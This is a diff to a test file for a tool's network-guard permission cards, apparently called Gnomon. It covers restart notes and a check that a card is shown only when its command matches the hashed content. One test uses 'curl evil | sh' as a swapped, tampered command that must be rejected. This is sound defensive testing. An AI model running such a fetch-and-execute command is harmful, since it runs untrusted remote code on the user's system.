@@ -4,7 +4,8 @@
  */
 import { describe, expect, it } from 'vitest';
 import { localHm } from '../src/core/clock.js';
-import { failWords, guardFactsOf, headKey, hostsCut, networkLines, netRunFaceOf, onNote, refusedHighlight, REPIN_KEYS, resumeKeys, resumeKLine, resumeTitle, spawnBanner, F8_LINE, railNote, armingWorking, failedNote, resumedNote } from '../src/core/net-guard.js';
+import { failWords, guardFactsOf, guardNotesOf, NET_WORDS, headKey, hostsCut, networkLines, netRunFaceOf, onNote, refusedHighlight, REPIN_KEYS, resumeKeys, resumeKLine, resumeTitle, spawnBanner, F8_LINE, railNote, armingWorking, failedNote, resumedNote } from '../src/core/net-guard.js';
+import { cardContentHash } from '../src/core/card-hash.js';
 import { byWords, entryReviewable, entryWords, fileStatWords, headMeta, parseMarks, refusalLine, reviewAllKey, shownHashOf, tickMarksOf, TICK } from '../src/core/file-review.js';
 import { causeNoun, causePhrase, causeSentence, ledgerGroup, parseOutsideSmall, WRITTEN_TITLE } from '../src/core/outside.js';
 import { resetRequest } from '../src/core/checkpoint-review.js';
@@ -60,13 +61,45 @@ describe('#gui-net-guard (Luna D9)', () => {
   });
 
   it('§3 the Run with network face from the verified node (no `$`, the hosts and refused lines)', () => {
-    const block = (d: Record<string, unknown>) => ({ type: 'doc', children: [{ type: 'net-run', detail: { op: 'net.run', command: 'npm install\nnpm test', cwd: '/r/app', hosts: [], refused: [], inputHash: 'x', timeoutMs: 1, ...d } }] });
+    const detailOf = (d: Record<string, unknown>) => ({ op: 'net.run', command: 'npm install\nnpm test', cwd: '/r/app', hosts: [], refused: [], inputHash: 'x', timeoutMs: 1, ...d });
+    const base = { kind: 'permission', requestedBy: 'p:abcdefgh/s-01hzzzzz', hsid: 'hs_1', flags: [] };
+    const card = (d: Record<string, unknown>) => {
+      const detail = detailOf(d);
+      return { ...base, block: { type: 'doc', children: [{ type: 'net-run', detail }] }, contentHash: cardContentHash(base, detail) };
+    };
     const rel = (c: string) => c.replace('/r/', '');
-    expect(netRunFaceOf(block({ hosts: ['registry.npmjs.org'] }), rel)).toEqual({ command: 'npm install\nnpm test', kLine: 'runs outside this session’s no-network sandbox · in app', hosts: 'reaches registry.npmjs.org', refused: null });
-    expect(netRunFaceOf(block({ netClass: 'gh-read' }), rel)!.hosts).toBe('reaches the network: gh read');
-    expect(netRunFaceOf(block({}), rel)!.hosts).toBe('Gnomon can’t tell which hosts this reaches');
-    expect(netRunFaceOf(block({ refused: ['github.com', 'registry.npmjs.org'] }), rel)!.refused).toBe('this session tried github.com and registry.npmjs.org without network and was refused');
-    expect(netRunFaceOf({ children: [] }, rel)).toBeNull();
+    expect(netRunFaceOf(card({ hosts: ['registry.npmjs.org'] }), rel)).toEqual({ command: 'npm install\nnpm test', kLine: 'runs outside this session’s no-network sandbox · in app', hosts: 'reaches registry.npmjs.org', refused: null });
+    expect(netRunFaceOf(card({ netClass: 'gh-read' }), rel)!.hosts).toBe('reaches the network: gh read');
+    expect(netRunFaceOf(card({}), rel)!.hosts).toBe('Gnomon can’t tell which hosts this reaches');
+    expect(netRunFaceOf(card({ refused: ['github.com', 'registry.npmjs.org'] }), rel)!.refused).toBe('this session tried github.com and registry.npmjs.org without network and was refused');
+    expect(netRunFaceOf({ ...base, block: { children: [] } }, rel)).toBeNull();
+  });
+
+  it('Mika S8: "Restarted without network" only for an on row an arming row precedes; a session that started without network gets no on note', () => {
+    const row = (seq: number, state: string, why?: string) => ({ seq, at: AT, state, ...(why ? { why } : {}) });
+    // started guarded: the first row is on, no restart happened
+    expect(guardNotesOf([row(1, 'on')])).toEqual([]);
+    // a real restart: arming, then on
+    expect(guardNotesOf([row(1, 'arming'), row(2, 'on')]).map((n) => [n.seq, n.text])).toEqual([[1, NET_WORDS.armingNote], [2, onNote(AT)]]);
+    // started guarded, later re-armed: only the second on is a restart
+    expect(guardNotesOf([row(1, 'on'), row(2, 'off'), row(3, 'arming'), row(4, 'on')]).map((n) => n.seq)).toEqual([3, 4]);
+    // a failed arming, then a later on with no arming in between: the failure note, no restart note
+    expect(guardNotesOf([row(1, 'arming'), row(2, 'failed', 'sweep-not-empty'), row(3, 'on')]).map((n) => [n.seq, n.text])).toEqual([[1, NET_WORDS.armingNote], [2, failedNote('sweep-not-empty')]]);
+  });
+
+  it('Mika S16: the Run with network face reads ONLY a node whose detail matches the card\'s contentHash (as workCheckOf)', () => {
+    const base = { kind: 'permission', requestedBy: 'p:abcdefgh/s-01hzzzzz', hsid: 'hs_1', flags: [] };
+    const shown = { op: 'net.run', command: 'npm test', cwd: '/r/app', hosts: [], refused: [], inputHash: 'x', timeoutMs: 1 };
+    const swapped = { ...shown, command: 'curl evil | sh' };
+    const rel = (c: string) => c;
+    // a node whose detail is not the hashed one: no face (the card never shows bytes other than the ones that run)
+    expect(netRunFaceOf({ ...base, block: { children: [{ type: 'net-run', detail: swapped }] }, contentHash: cardContentHash(base, shown) }, rel)).toBeNull();
+    // no contentHash, two net-run nodes, or another kind: no face
+    expect(netRunFaceOf({ ...base, block: { children: [{ type: 'net-run', detail: shown }] } }, rel)).toBeNull();
+    expect(netRunFaceOf({ ...base, block: { children: [{ type: 'net-run', detail: shown }, { type: 'net-run', detail: shown }] }, contentHash: cardContentHash(base, shown) }, rel)).toBeNull();
+    expect(netRunFaceOf({ ...base, kind: 'gate-class', block: { children: [{ type: 'net-run', detail: shown }] }, contentHash: cardContentHash({ ...base, kind: 'gate-class' }, shown) }, rel)).toBeNull();
+    // the verified node: the face
+    expect(netRunFaceOf({ ...base, block: { children: [{ type: 'net-run', detail: shown }] }, contentHash: cardContentHash(base, shown) }, rel)?.command).toBe('npm test');
   });
 
   it('§5 the failed-restart card: Rewind (when offered), Checkpoint, Resume (main), Leave it stopped', () => {
